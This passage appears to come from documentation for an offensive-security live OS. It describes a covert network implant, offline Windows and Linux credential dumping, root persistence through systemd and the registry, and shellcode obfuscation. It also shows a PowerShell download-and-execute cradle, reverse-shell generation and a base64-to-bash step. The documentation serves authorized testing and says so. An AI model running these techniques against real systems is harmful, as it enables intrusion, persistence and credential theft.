+<img src="https://leosmith.wtf/rice/img/hashcat_in_kitchen.png" alt="Hashcat mode running on a steam deck" style="display:block;width:100%;max-width:680px;margin:14px 0;border-radius:10px;border:1px solid rgba(128,128,128,.35);">
+
+<div class="section-head">Staging the hashcat folder</div>
+<pre>
+hashcat/
+├── completed/
+├── debug
+├── hash.0
+├── hash.1400
+├── hash.1800
+├── hash.3200
+├── rule.rule
+└── wordlist/
+    ├── custom2.txt
+    └── custom.txt
+</pre>
+<ul>
+  <li><strong><code>hash.[mode]</code></strong> — one file per hashcat mode (<code>hash.3200</code> for bcrypt, <code>hash.1800</code> for sha512crypt, and so on). The mode number tells the script how to attack each file.</li>
+  <li><strong>Wordlists</strong> — by default hashes are tested against all of <code>SecLists/Passwords/**/*.txt</code>. Rockyou is <em>not</em> extracted for you: to get every archive unpacked, build with <em>all of the tools</em> selected. Your own lists go in <code>wordlist/</code> as plain <code>.txt</code>.</li>
+  <li><strong><code>rule.rule</code></strong> — optional hashcat rules file, applied automatically.</li>
+  <li><strong><code>completed/</code></strong> — where cracked passwords land as <code>cracked.[mode]</code> files after the run.</li>
+</ul>
+
+<div class="section-head">Debugging a run</div>
+<p>Same convention as every mode:</p>
+<pre>
+touch path/to/loot/hashcat/debug
+</pre>
+<p>That drops you into a shell right before cracking starts — quit the shell and the script takes over. After execution, <code>debug.log</code> in the hashcat folder holds every command's output, so you can read what happened overnight or why nothing did.</p>
+<img src="https://leosmith.wtf/rice/img/hashcat_debug_shell.png" alt="Hashcat mode debug shell" style="display:block;width:100%;max-width:680px;margin:14px 0;border-radius:10px;border:1px solid rgba(128,128,128,.35);">
+
+<div class="section-head">Hardware compatibility</div>
+<p>The .iso can support intel, AMD and nvidia GPUs — pick at build time. The script also sets specific <code>HSA_OVERRIDE_GFX_VERSION</code> values for handhelds like the Steam Deck. Honest sizing: if your hardware is Intel-only, build Intel-only and enjoy a ~7 GB .iso instead of a 25 GB monster.</p>
+<img src="https://leosmith.wtf/rice/img/hashcat_hardware.png" alt="Hashcat hardware compatibility prompt" style="display:block;width:100%;max-width:680px;margin:14px 0;border-radius:10px;border:1px solid rgba(128,128,128,.35);">
+`
+    },
+    {
+      id: 'dropbox-mode',
+      section: 'BOOT MODES',
+      title: 'Dropbox mode',
+      sub: 'Turn any computer on the client network into a headless implant — reachable only through your VPN.',
+      content: `
+<p>Drop a <code>dropbox/</code> folder in the LOOT partition and the machine halts its boot and becomes a dropbox: no login prompt, no services beyond the implant, keyboard disabled. The idea — a raspberry pi is a fine dropbox but not stealthy, and it's not already <em>on</em> the client network. A dumb USB stick turning an already-connected box into a dropbox means you can dump hashes on it with os_killer and spray them across the network for password reuse. An easy win from a USB stick.</p>
+<p>The code lives in <code>overlay/airootfs/etc/p3ng0s/dropbox/</code>. This is the configuration-heavy mode.</p>
+
+<div class="section-head">Staging the dropbox folder</div>
+<pre>
+dropbox/
+├── client.ovpn
+├── config
+├── debug
+├── splash.png
+├── conquest.toml
+├── sshd_config
+└── stunnel.conf
+</pre>
+<p>The mandatory trio is <code>config</code>, <code>client.ovpn</code> and <code>stunnel.conf</code> — everything else is optional:</p>
+<pre>
+# Config file for the routing data of the dropbox
+SERVER_IP="VPS_IP_ADDRESS"
+# Interface to randomize ip on
+INTERFACE="INTERFACE_FOR_NETHIDE"
+</pre>
+<p><strong>OpenVPN through stunnel is mandatory.</strong> Most corporate networks block outgoing OpenVPN traffic, so p3ng0s only supports it wrapped in SSL via stunnel. You need a VPS running the stunnel + OpenVPN pair — the author's tutorial covers the full setup: <a href="https://leosmith.wtf/blog/hiding-openvpn-traffic.html">Hiding OpenVPN traffic through SSL with stunnel</a>. If you don't know which interface nethide should rotate, delete that line.</p>
+
+<div class="section-head">Splash screen</div>
+<p>By default the dropbox disables the keyboard and displays a very obviously-not-stealthy splash. For covert work, provide <code>dropbox/splash.png</code> — the image must match the screen's resolution exactly or you get black borders.</p>
+<img src="https://leosmith.wtf/rice/img/dropbox_default_splash.png" alt="Default dropbox splash screen" style="display:block;width:100%;max-width:680px;margin:14px 0;border-radius:10px;border:1px solid rgba(128,128,128,.35);">
+<img src="https://leosmith.wtf/rice/img/dropbox_corpo_screen.png" alt="Dropbox with corporate splash screen" style="display:block;width:100%;max-width:680px;margin:14px 0;border-radius:10px;border:1px solid rgba(128,128,128,.35);">
+
+<div class="section-head">Usage</div>
+<p>The dropbox keeps only what the implant needs: <code>sshd.socket</code>, <code>openvpn-client@client.service</code>, <code>stunnel.service</code>, <code>conquest.service</code> (pre-installed via <a href="https://aur.archlinux.org/packages/conquest-git">conquest-git</a>, profile optional in <code>conquest.toml</code>) and a VNC server with a dwm GUI as the live user. Critical detail: sshd listens on <code>tun0</code> <strong>only</strong> — the box is unreachable from the local network, reachable only through your VPN.</p>
+<pre>
+ssh -L 5901:127.0.0.1:5901 p4p1-live@internal.vpn.ip
+</pre>
+<p>Then connect to the shared desktop — no credentials, every operator sees the same screen, which makes it a shared workspace:</p>
+<pre>
+vncviewer localhost:5901
+</pre>
+<img src="https://leosmith.wtf/rice/img/dropbox_vnc.png" alt="Shared VNC desktop session" style="display:block;width:100%;max-width:680px;margin:14px 0;border-radius:10px;border:1px solid rgba(128,128,128,.35);">
+
+<div class="section-head">Network hiding (nethide)</div>
+<p>When the blue team starts hunting, rotate the interface IP set in <code>INTERFACE</code>. One-shot rotation:</p>
+<pre>
+sudo systemctl start p3ng0s-dropbox-nethide.service
+</pre>
+<p>Or be properly annoying — rotate automatically every other hour:</p>
+<pre>
+sudo systemctl start p3ng0s-dropbox-nethide.timer
+</pre>
+<div class="callout info">
+  <div class="c-label">TWO INTERFACES</div>
+  Run attacks on the interface connected to the client network, and keep the VPN/stunnel link on a second interface (e.g. a phone sharing USB). Rotating the VPN-side IP kills your sshd during the rotation — the separation keeps your link alive while the attack-side address churns.
+</div>
+
+<div class="section-head">Debugging</div>
+<p><code>touch dropbox/debug</code> gives a shell after initialization so you can check interfaces and connectivity. Before the splash takes over, the dropbox prints its VPN-side IP and setup output on screen — read it before walking away. Logs: <code>debug.log</code> (setup history) and <code>network_rotate.log</code> (every nethide rotation with timestamps and IPs).</p>
+<img src="https://leosmith.wtf/rice/img/dropbox_running.png" alt="Dropbox mode boot output" style="display:block;width:100%;max-width:680px;margin:14px 0;border-radius:10px;border:1px solid rgba(128,128,128,.35);">
+`
+    },
+    {
+      id: 'certs-and-registry',
+      section: 'BOOT MODES',
+      title: 'Certificate & registry modes',
+      sub: 'Two quiet LOOT folders: auto-trusted corporate certs, and .reg payloads staged for os_killer.',
+      content: `
+<p>Two minor boot modes that make corporate environments livable. Neither is dramatic — one fixes certificate hell forever, the other stages registry payloads for os_killer to fire later.</p>
+
+<div class="section-head">Certificate mode</div>
+<p>Corporate environments with custom certificates are a pain: every tool complains, every time. Drop a <code>certs/</code> folder in the LOOT partition with all your <code>.cer</code> files and they are installed as trusted on the .iso at boot — once, silently, never bothering you again.</p>
+<pre>
+certs/
+├── first_certificate.cer
+├── second_certificate.cer
+└── debug
+</pre>
+<p>The <code>debug</code> file works here too, same convention. This mode runs once at boot and is never executed again — it is the quietest of the three.</p>
+<img src="https://leosmith.wtf/rice/img/certs_running.png" alt="Certificate mode boot output" style="display:block;width:100%;max-width:680px;margin:14px 0;border-radius:10px;border:1px solid rgba(128,128,128,.35);">
+
+<div class="section-head">Registry mode</div>
+<p>A <code>reg/</code> folder holds <code>.reg</code> payload files that <code>os_killer.sh</code> (see the os_killer modules) can run directly against a target's registry hives. The naming convention is the whole interface — files must be named <code>HIVE_name-of-the-attack.reg</code>:</p>
+<pre>
+reg/
+├── SOFTWARE_defender-exclude-persistence.reg
+├── SOFTWARE_exe-on-user-login.reg
+└── SYSTEM_service-start-on-boot.reg
+</pre>
+<p>When os_killer finds <code>*.reg</code> files in this folder it lists them so you can fire the right attack at the right hive — for example, making your agent autostart on the target. The author notes it also has great sysadmin potential.</p>
+
+<div class="callout tip">
+  <div class="c-label">STAGE BEFORE THE ENGAGEMENT</div>
+  Both folders are prep work: the certs save you in-tool pain later, and the reg files only exist if you wrote them before booting. Build these into your standard LOOT template so they ship on every stick.
+</div>
+`
+    },
+    {
+      id: 'loot-extras',
+      section: 'BOOT MODES',
+      title: 'LOOT extras: agents, keys, notes, VMs',
+      sub: 'The remaining LOOT files that power os_killer, autocompletion and the VM workflow.',
+      content: `
+<p>Beyond the boot-mode folders, the LOOT partition takes a handful of files that other parts of the system consume — mostly by os_killer and the desktop tooling. The full picture:</p>
+<pre>
+loot/
+├── agent.elf
+├── agent.exe
+├── agent.svc.exe
+├── bitlocker.txt
+├── luks.txt
+├── notes
+│   └── files.md
+└── qemu
+    ├── config.json
+    ├── vitio-win.iso
+    ├── Windows.img
+    └── windows.iso
+</pre>
+<table>
+  <thead><tr><th>Path</th><th>Consumer</th><th>Job</th></tr></thead>
+  <tbody>
+    <tr><td><code>agent.elf</code> / <code>agent.exe</code> / <code>agent.svc.exe</code></td><td>os_killer</td><td>Agents installed onto target machines — the Linux one doubles as the systemd-infection payload</td></tr>
+    <tr><td><code>bitlocker.txt</code></td><td>os_killer (Windows)</td><td>One BitLocker key per line, bulk-tried against the target drive</td></tr>
+    <tr><td><code>luks.txt</code></td><td>os_killer (Linux)</td><td>Same idea — LUKS passphrases tried in order</td></tr>
+    <tr><td><code>notes/*.md</code></td><td>bash autocompletion</td><td>Markdown notes become command shortcuts on the live system — drop in your engagement runbook</td></tr>
+    <tr><td><code>qemu/</code></td><td>dmenu Windows VM</td><td>VM config and images — only useful if you built the .iso with the full package set (see the dmenu menus module)</td></tr>
+  </tbody>
+</table>
+
+<div class="callout warn">
+  <div class="c-label">STAGE THIS BEFORE YOU NEED IT</div>
+  These files are consumed at boot or mid-attack, when it is far too late to go fetch them. Agents must match your targets (elf for Linux, exe / svc.exe for Windows), and the key lists are only as good as the intel you put in them. Make this tree part of your engagement prep.
+</div>
+
+<div class="callout info">
+  <div class="c-label">WHY NOTES MATTER</div>
+  The <code>notes/</code> folder is the sneaky one: markdown files in there get pulled into bash autocompletion automatically, which turns your own engagement notes into executable command shortcuts on any p3ng0s boot.
+</div>
+`
+    },
+    {
+      id: 'git-appocalypse',
+      section: 'TOOLING',
+      title: 'git-appocalypse',
+      sub: 'How p3ng0s installs pentest tools without dependency hell: clone, build, drop in /opt.',
+      content: `
+<p>git-appocalypse is the piece of the <code>packager</code> repo that answers "how does a live OS ship fifty pentest tools that aren't in the repos?" — by cloning and building every one of them from source into <code>/opt/</code>, isolated from the system: pentest tools land in <code>/opt/pentest</code>, dev tools in <code>/opt/dev</code>. No dependency hell, no AUR roulette at boot — it is all settled at build time.</p>
+<img src="https://leosmith.wtf/rice/img/git-apocalypse.png" alt="git-appocalypse in action" style="display:block;width:100%;max-width:680px;margin:14px 0;border-radius:10px;border:1px solid rgba(128,128,128,.35);">
+
+<div class="section-head">The tools .json</div>
+<p>The toolset is driven by a .json with three arrays — <code>pentest_tools</code>, <code>dev_tools</code> and <code>windows_tools</code>. Each entry has a <code>name</code>, a <code>url</code> to clone, and an <code>install</code> list of commands run in the cloned tree:</p>
+<pre>
+"pentest_tools": [
+  {
+    "name": "impacket",
+    "url": "https://github.com/fortra/impacket",
+    "install": [
+      "python -m venv .",
+      "./bin/pip install -U .",
+      "find ./bin -type f -executable -exec sed -i \"1s|#!.*python|#!/opt/pentest/impacket/bin/python|\" {} +"
+    ]
+  },
+  {
+    "name": "seclists",
+    "url": "https://github.com/danielmiessler/SecLists",
+    "install": []
+  }
+]
+</pre>
+<p>Note the impacket trick: it builds in a private venv, then a <code>find</code> rewrites every executable's shebang to the venv's python. Reuse that <code>find</code> command for any python-venv tool you add — that's what keeps the venv working from <code>/opt</code>.</p>
+
+<div class="section-head">Wiring it into the build</div>
+<ul>
+  <li>Feed your own .json at build time with <code>./build.sh -g /tmp/tools.json</code> — and then pick <strong>Default</strong> at the packager prompt, which respects your custom list.</li>
+  <li>Repo-packaged dependencies go in <code>overlay/packages.x86_64</code> — the full default list lives at <a href="https://github.com/p3ng0s/archlive/blob/main/overlay/packages.x86_64">overlay/packages.x86_64</a> on the repo.</li>
+</ul>
+
+<div class="callout tip">
+  <div class="c-label">CURATE, DON'T HOARD</div>
+  Every tool you add grows the .iso and the build time. The default list is already substantial (nxc, burp, conquest and friends) — add your own staples, skip the "might be nice someday" pile.
+</div>
+`
+    },
+    {
+      id: 'swiss-parse',
+      section: 'TOOLING',
+      title: 'swiss_parse.py',
+      sub: 'A personal script dump that became a tool: payload ciphers, reverse shells and faithful Docker clones.',
+      content: `
+<p><code>swiss_parse.py</code> lives at <code>~/payload/swiss_parse.py</code> on the live system — the author's personal python script dump, maintained for about a year. It has three modes, and one design rule runs through all of them: <strong>bash redirection to the fullest</strong>. Snippets print to stdout or stderr on purpose, so one run can split its output into multiple files with plain redirection.</p>
+
+<div class="section-head">Cipher mode</div>
+<p>Generates code blocks for VBA, C# and PowerShell payloads, and ciphers <code>.bin</code> shellcode with a Cesar + incrementing XOR combo — reversible, and every output ships with the matching decoder snippet (for example the C# <code>for</code> loop that reverses the cipher at runtime).</p>
+<pre>
+python swiss_parse.py cipher -f ~/payload/monarch.http_x64.bin -o /tmp/shellcode.cs -c 2 -x 150 -l cs 2> /tmp/decription_snippet.cs
+</pre>
+<p>There is also a PowerShell base64 one-liner encryptor:</p>
+<pre>
+python swiss_parse.py cipher -e '(new-object net.webclient).downloadString("http://127.0.0.1/installer.ps1") | IEX'
+</pre>
+<p>Then run it on the Windows target with <code>powershell.exe -ep bypass -enc ABBcccDdd=</code>.</p>
+<img src="https://leosmith.wtf/rice/img/swiss_parse_cipher.png" alt="swiss_parse cipher mode output" style="display:block;width:100%;max-width:680px;margin:14px 0;border-radius:10px;border:1px solid rgba(128,128,128,.35);">
+
+<div class="section-head">Reverse shell mode</div>
+<p>Generates the classic reverse-shell list to throw at a machine. Press <code>[Enter]</code> after generation and it starts an ncat listener for you. With <code>-b</code> every payload is base64-encoded — decode on the target with <code>echo &lt;payload&gt; | base64 -d | bash</code>:</p>
+<pre>
+python swiss_parse.py revshell -i 127.0.0.1 -p 1234 -b 2> /tmp/list.txt
+</pre>
+<img src="https://leosmith.wtf/rice/img/swiss_parse_revshell.png" alt="swiss_parse revshell mode output" style="display:block;width:100%;max-width:680px;margin:14px 0;border-radius:10px;border:1px solid rgba(128,128,128,.35);">
+
+<div class="section-head">SSH to Dockerfile mode</div>
+<p>p3ng0s is Arch; targets are often Debian-flavored. <code>sshdocker</code> sshes to a host, reads its OS version, and generates a Dockerfile with the matching distro — ubuntu, debian, opensuse-leap, fedora or alpine — so you can rehearse attacks against a faithful clone:</p>
+<pre>
+python swiss_parse.py sshdocker -i 10.8.0.5 -u p4p1-live -p p4p1 2> /tmp/Dockerfile
+python swiss_parse.py sshdocker -g debian 2> /tmp/Dockerfile
+</pre>
+<img src="https://leosmith.wtf/rice/img/swiss_parse_sshdocker.png" alt="swiss_parse sshdocker generating a Dockerfile" style="display:block;width:100%;max-width:680px;margin:14px 0;border-radius:10px;border:1px solid rgba(128,128,128,.35);">
+
+<div class="callout warn">
+  <div class="c-label">AUTHORIZED SYSTEMS ONLY</div>
+  Payload generation is prep work — where those payloads end up is your responsibility. Lab machines and contracted engagements, always.
+</div>
+`
+    },
+    {
+      id: 'os-killer-windows',
+      section: 'DAILY OPERATION',
+      title: 'os_killer: Windows attacks',
+      sub: 'Offline attacks against an installed Windows that has not booted yet — BitLocker, hash dumps, registry persistence.',
+      content: `
+<p><code>os_killer.sh</code> is the physical-access payoff. Boot the stick <strong>without</strong> any LOOT mode folder and the tty dialog offers the GUI or "nuke installed OS" — that launches os_killer as root against a target OS that has not booted yet. It supports Windows and Linux (no macOS planned), and it asks you to pick the OS <strong>partition</strong>, not the whole drive.</p>
+<img src="https://leosmith.wtf/rice/img/os_killer_pick.png" alt="os_killer target selection" style="display:block;width:100%;max-width:680px;margin:14px 0;border-radius:10px;border:1px solid rgba(128,128,128,.35);">
+
+<div class="section-head">BitLocker</div>
+<p>BitLocker is supported by default. Keys in <code>loot/bitlocker.txt</code> — one per line — are bulk-tried against the drive, which is exactly what you want when IT handed the client 2-3 recovery keys and you talked your way into the server room. No match? You get a manual key prompt.</p>
+
+<div class="section-head">Dirty and hibernated drives</div>
+<p>Windows 11 fast-startup makes drives "dirty" (hibernated). os_killer gives you two options:</p>
+<ul>
+  <li><strong>Read-Only mode</strong> — maximum stealth, limited attack surface, nothing on the drive changes.</li>
+  <li><strong>Fix with <code>ntfsfix</code> and nuke the hibernation</strong> — full access, and the end-user loses all hibernated progress. Oups.</li>
+</ul>
+<img src="https://leosmith.wtf/rice/img/os_killer_dirty.png" alt="os_killer dirty drive options" style="display:block;width:100%;max-width:680px;margin:14px 0;border-radius:10px;border:1px solid rgba(128,128,128,.35);">
+
+<div class="section-head">The attacks</div>
+<ul>
+  <li><strong>Credential dump</strong> — copies <code>SAM</code>, <code>SYSTEM</code>, <code>SECURITY</code> and <code>SOFTWARE</code> to the LOOT partition; <code>secretsdump.py</code> turns them into quick cleartext wins.</li>
+  <li><strong>Hashcat chain</strong> — dump hashes straight into <code>loot/hashcat/hash.1000</code> (NTLM) and the next boot cycle of the stick automatically starts cracking them. Physical access today, cracked passwords tomorrow.</li>
+  <li><strong>Agent install</strong> — deploys the LOOT agents (<code>agent.exe</code>, <code>agent.svc.exe</code>) onto the machine.</li>
+  <li><strong>Certificate dump</strong> — every certificate lands in <code>loot/certs/*.cer</code>, and the certs boot mode auto-installs them on your next p3ng0s boot.</li>
+</ul>
+<img src="https://leosmith.wtf/rice/img/os_killer_windows_attacks.png" alt="os_killer Windows attacks menu" style="display:block;width:100%;max-width:680px;margin:14px 0;border-radius:10px;border:1px solid rgba(128,128,128,.35);">
+
+<div class="section-head">Registry attacks</div>
+<p>The <code>.reg</code> files staged in <code>loot/reg/</code> (naming: <code>HIVE_title-of-the-attack.reg</code>, see the certificate & registry module) are parsed and run directly against the chosen hives — for example enabling autostart for the agents you just installed.</p>
+<img src="https://leosmith.wtf/rice/img/os_killer_reg_attacks.png" alt="os_killer registry attacks" style="display:block;width:100%;max-width:680px;margin:14px 0;border-radius:10px;border:1px solid rgba(128,128,128,.35);">
+
+<div class="callout warn">
+  <div class="c-label">AUTHORIZED HARDWARE ONLY</div>
+  This is offline attack tooling against powered-off machines. It exists for scheduled physical engagements and your own lab boxes — nowhere else.
+</div>
+`
+    },
+    {
+      id: 'os-killer-linux',
+      section: 'DAILY OPERATION',
+      title: 'os_killer: Linux attacks',
+      sub: 'The lighter os_killer side: LUKS keys, credential dumps, chroot and a systemd infection.',
+      content: `
+<p>The Linux side of os_killer is deliberately lighter than the Windows one — same tty entry, same partition-level targeting, fewer bells. It covers the reliable classics against an installed Linux that has not booted yet.</p>
+
+<div class="section-head">LUKS</div>
+<p>Mirror of the BitLocker flow: passphrases in <code>loot/luks.txt</code> — one per line — are bulk-tried against the target's LUKS container. No hit, and you get a manual prompt. This is where recon and client intel pay off: a good key list opens the drive without a console scene.</p>
+
+<div class="section-head">The attacks</div>
+<ul>
+  <li><strong>Password dumping</strong> — same family of extraction attacks as the Windows side, pulling credentials off the target filesystem.</li>
+  <li><strong>Chroot</strong> — drop into the target install to poke at it interactively.</li>
+  <li><strong>Systemd infection</strong> — the good one: it creates a service that runs your <code>loot/agent.elf</code> as <strong>root at target boot</strong>. Plug in during physical access, walk away, and the box joins your infrastructure next time someone turns it on.</li>
+</ul>
+<img src="https://leosmith.wtf/rice/img/os_killer_linux.png" alt="os_killer Linux attacks menu" style="display:block;width:100%;max-width:680px;margin:14px 0;border-radius:10px;border:1px solid rgba(128,128,128,.35);">
+
+<div class="callout tip">
+  <div class="c-label">PERSPECTIVE</div>
+  In the author's words: "Nothing crazy just good to have." The attacks are old and reliable, automated. The value is the sequencing — stage the agent and key lists in LOOT beforehand and the whole thing is two prompts deep at the target machine.
+</div>
+
+<div class="callout warn">
+  <div class="c-label">AUTHORIZED HARDWARE ONLY</div>
+  Same rule as the Windows module: lab machines and scheduled engagements. The systemd infection is real persistence tooling.
+</div>
+`
+    },
+    {
+      id: 'udev-automation',
+      section: 'DAILY OPERATION',
+      title: 'udev automation: autowifimon & display.sh',
+      sub: 'Plug it in and it just works — the udev rule pattern behind two quality-of-life helpers.',
+      content: `
+<p>Two p3ng0s helpers share one pattern: a <strong>udev rule fires a systemd unit the moment hardware appears</strong>. No GUI, no polling, no commands to remember. Learn the pattern once and you can extend it to your own gear.</p>
+
+<div class="section-head">autowifimon.sh — auto monitor mode</div>
+<p>Wifi dongles you only ever use in monitor mode can jump straight into monitor mode when plugged into the live system. It is opt-in per device, because not every card deserves it. Get the dongle's VendorID/ProductID with <code>lsusb</code>, then add a rule to <code>overlay/airootfs/etc/udev/rules.d/99-wifi-attach.rule</code>:</p>
+<pre>
+ACTION=="add|bind", SUBSYSTEM=="net", KERNEL=="w*", ATTRS{idVendor}=="VENDOR_ID", ATTRS{idProduct}=="PRODUCT_ID", TAG+="systemd", ENV{SYSTEMD_WANTS}+="auto-wifi-mon@%k.service"
+</pre>
+<p>Replace <code>VENDOR_ID</code> and <code>PRODUCT_ID</code> with your dongle's values. Manual trigger without replugging:</p>
+<pre>
+systemctl start auto-wifi-mon@[Interface Name].service
+</pre>
+
+<div class="section-head">display.sh — auto display profiles</div>
+<p>When an external monitor is plugged in, a display profile — keyed by screen size — is applied automatically. Profiles are edited directly in <code>overlay/airootfs/etc/p3ng0s/display.sh</code>:</p>
+<img src="https://leosmith.wtf/rice/img/display_profile_ex.png" alt="display.sh profile example" style="display:block;width:100%;max-width:680px;margin:14px 0;border-radius:10px;border:1px solid rgba(128,128,128,.35);">
+<div class="callout warn">
+  <div class="c-label">THE feh LINE MATTERS</div>
+  The <code>feh</code> command inside each profile is what stretches your wallpaper to the new resolution. Break it and every hotplug gives you a beautiful monitor with a stamp-sized wallpaper.
+</div>
+
+<div class="callout tip">
+  <div class="c-label">ONE PATTERN, MANY USES</div>
+  The Windows VM module uses the exact same udev <code>TAG</code> mechanism for USB passthrough to qemu. Internalize this pattern once — udev rule, systemd unit, done — and p3ng0s' hardware magic stops being magic.
+</div>
+`
+    },
+    {
+      id: 'dwm-desktop',
+      section: 'DAILY OPERATION',
+      title: 'The dwm desktop',
+      sub: 'Three boot modes, a keyboard-first keymap, xmenu and a touchscreen keyboard for handhelds.',
+      content: `
+<p>The GUI is the author's own rice, built on custom forks of suckless software — not for the philosophy, he just loves C. It is keyboard-heavy tiling by default, with enough menus that a mouse still works when you're holding a Steam Deck.</p>
+
+<div class="section-head">Window manager modes</div>
+<p>The dwm fork is based on version 6.2 and ships three modes, picked from the tty boot dialog (options 2/3):</p>
+<table>
+  <thead><tr><th>Mode</th><th>What runs</th><th>When</th></tr></thead>
+  <tbody>
+    <tr><td><strong>normal</strong></td><td>All background utilities + GPU acceleration</td><td>Installed/daily use</td></tr>
+    <tr><td><strong>live</strong></td><td>Same minus the GPU stack</td><td>The .iso default</td></tr>
+    <tr><td><strong>light</strong></td><td>Nothing on startup — no picom etc.</td><td>Old hardware</td></tr>
+  </tbody>
+</table>
+<img src="https://leosmith.wtf/rice/img/dwm_modes.png" alt="dwm boot mode selection" style="display:block;width:100%;max-width:680px;margin:14px 0;border-radius:10px;border:1px solid rgba(128,128,128,.35);">
+
+<div class="section-head">The core keymap</div>
+<table>
+  <thead><tr><th>Shortcut</th><th>Action</th></tr></thead>
+  <tbody>
+    <tr><td><code>Alt+Space</code></td><td>dmenu_run — app launcher</td></tr>
+    <tr><td><code>Alt+Enter</code></td><td>st with tmux (<code>Ctrl+Enter</code> variants for plain st / tmux re-attach)</td></tr>
+    <tr><td><code>Alt+Shift+q</code> / <code>Alt+Shift+e</code></td><td>Close window / exit dwm</td></tr>
+    <tr><td><code>Alt+Shift+l</code></td><td>Lock: <code>i3lock-fancy -p -t Oh hell no!</code></td></tr>
+    <tr><td><code>Alt+Tab</code></td><td>skippy-xd window exposer</td></tr>
+    <tr><td><code>Alt+w</code> / <code>Alt+Shift+w</code></td><td>st nmtui (wifi) / wireshark</td></tr>
+    <tr><td><code>Alt+r</code> / <code>Alt+Shift+d</code></td><td>ranger / display.sh</td></tr>
+    <tr><td><code>Alt+p</code> / <code>Alt+Shift+o</code> / <code>Alt+v</code></td><td>Auto-typing / VPN menu / Windows VM menu</td></tr>
+    <tr><td><code>Alt+Shift+m</code> / <code>Alt+Shift+p</code></td><td>Manpage menu / shutdown-reboot menu</td></tr>
+    <tr><td><code>Alt+x</code> / <code>Alt+Shift+b</code></td><td>flameshot screenshot / BurpSuite</td></tr>
+  </tbody>
+</table>
+<p>Volume and brightness live on <code>Alt+[Arrow Key]</code>, and the full map is in the dwm man page — reachable from the desktop itself with <code>Alt+Shift+m</code>.</p>
+
+<div class="section-head">xmenu and the on-screen keyboard</div>
+<p>Right-click the desktop for <code>xmenu</code>, the application launcher — it also holds a VM installer entry (use at your own risk; see the warning) and a Help button into the manpage menu.</p>
+<img src="https://leosmith.wtf/rice/img/xmenu.png" alt="xmenu right-click application menu" style="display:block;width:100%;max-width:680px;margin:14px 0;border-radius:10px;border:1px solid rgba(128,128,128,.35);">
+<p>For handhelds and touchscreens: the on-screen keyboard opens with the <code>Super</code> key or Volume down. Hold a key for its extras (accents, numbers), and the third layout is a shortcut menu that triggers dwm keymap actions with one tap — great for Steam Decks.</p>
+<img src="https://leosmith.wtf/rice/img/svkdb_scrot.png" alt="On-screen keyboard on the p3ng0s desktop" style="display:block;width:100%;max-width:680px;margin:14px 0;border-radius:10px;border:1px solid rgba(128,128,128,.35);">
+
+<div class="callout warn">
+  <div class="c-label">LIVE OS ONLY</div>
+  Version 1.0 does not support bare-metal install at all — the xmenu installer entry is meant for installing an OS <em>inside a VM</em>, not p3ng0s onto a disk. Don't try it on real hardware.
+</div>
+`
+    },
+    {
+      id: 'terminal-workflow',
+      section: 'DAILY OPERATION',
+      title: 'The terminal workflow: vim, ranger, tmux',
+      sub: 'Where the engagement actually happens — and how tmux turns a session into an organized runbook.',
+      content: `
+<p>The st fork (based on 0.8.2, kept minimal) is where you will live. The workflow around it — vim, ranger and especially tmux — is designed so an engagement leaves structured, reusable state behind.</p>
+
+<div class="section-head">vim</div>
+<p>Plain vim (not neovim), configured via <code>overlay/airootfs/etc/skel/.vimrc</code>. Three things worth knowing:</p>
+<ul>
+  <li><code>vim term</code> — a terminal inside vim.</li>
+  <li><code>vim xss</code> — integrates with <code>xss_bomb</code> to edit payloads in a vim buffer.</li>
+  <li><code>[Space]+f</code> — greps the currently open codebase. Great for finding passwords in projects ;)</li>
+</ul>
+<img src="https://leosmith.wtf/rice/img/vim_motd.png" alt="vim with p3ng0s motd" style="display:block;width:100%;max-width:680px;margin:14px 0;border-radius:10px;border:1px solid rgba(128,128,128,.35);">
+
+<div class="section-head">ranger</div>
+<p>The main file browser — clean, vim-based, near-default config plus quality-of-life commands:</p>
+<table>
+  <thead><tr><th>Command</th><th>Does</th></tr></thead>
+  <tbody>
+    <tr><td><code>bg</code></td><td>Set file as wallpaper (<code>feh --bg-fill</code> + copy to <code>~/.wallpaper.png</code>)</td></tr>
+    <tr><td><code>bc</code></td><td>File to base64 → clipboard via xclip</td></tr>
+    <tr><td><code>ee</code></td><td>Extract any archive</td></tr>
+    <tr><td><code>do</code> / <code>di</code></td><td>GUI drag-out / drag-in (ripdrag)</td></tr>
+    <tr><td><code>mm</code></td><td>Mount a drive and cd to /mnt</td></tr>
+  </tbody>
+</table>
+<img src="https://leosmith.wtf/rice/img/ranger_scrot.png" alt="ranger file browser" style="display:block;width:100%;max-width:680px;margin:14px 0;border-radius:10px;border:1px solid rgba(128,128,128,.35);">
+
+<div class="section-head">tmux — the engagement engine</div>
+<p>The prefix is remapped to <code>Ctrl+a</code> so tmux nests cleanly inside ssh sessions (the server side keeps <code>Ctrl+b</code>, they don't fight). Config: <code>overlay/airootfs/etc/skel/.tmux.conf</code>. Two killer binds:</p>
+<ul>
+  <li><code>Ctrl+a P</code> — logs the whole pane to a file. Engagement note-taking, zero effort.</li>
+  <li><code>Ctrl+a S</code> — synchronizes panes to type on multiple ssh'd machines at once.</li>
+</ul>
+<p>The banner system is the real workflow: one tmux session per target machine, and per-tab variables set with the <code>set-target</code> commands — which then exist as exported bash variables in every pane of that session:</p>
+<pre>
+set-target -i 127.0.0.1    # $IP
+set-target -d google.com  # $DNS
+set-target -u Administrator  # $USERNAME
+set-target -p MYPassword123#  # $PASSWORD
+set-target -H hash:ntlm   # $HASH + $KRB5CCNAME
+set-target -t ticket.file
+set-target -s $PWD/scope.txt  # $SCOPE
+set-target -U http://$DNS/  # $URL
+</pre>
+<img src="https://leosmith.wtf/rice/img/tmux_banner.png" alt="tmux banner showing engagement variables" style="display:block;width:100%;max-width:680px;margin:14px 0;border-radius:10px;border:1px solid rgba(128,128,128,.35);">
+<div class="callout tip">
+  <div class="c-label">WHY THIS WINS</div>
+  The banner means the tab shows the target identity at a glance, the variables mean your notes and commands are copy-paste consistent across the whole session, and pane logging means the engagement documents itself. Discipline you get for free.
+</div>
+`
+    },
+    {
+      id: 'dmenu-menus',
+      section: 'DAILY OPERATION',
+      title: 'The dmenu menus',
+      sub: 'VPN connections, manpages, auto-typing and the qemu Windows VM — four menus that carry real work.',
+      content: `
+<p>The dmenu fork is based on 4.9, patched for click support and centered menus. Behind it live four workflows that each replace a clunky GUI app with two keystrokes.</p>
+
+<div class="section-head">VPN menu — Alt+Shift+o</div>
+<p>Searches every <code>.ovpn</code> under <code>$HOME</code>, lets you pick one, and systemd starts the connection. It supports <code>disconnect</code> and remembers the last profile for a quick <code>restart</code>. Connection output lives where systemd puts it:</p>
+<pre>
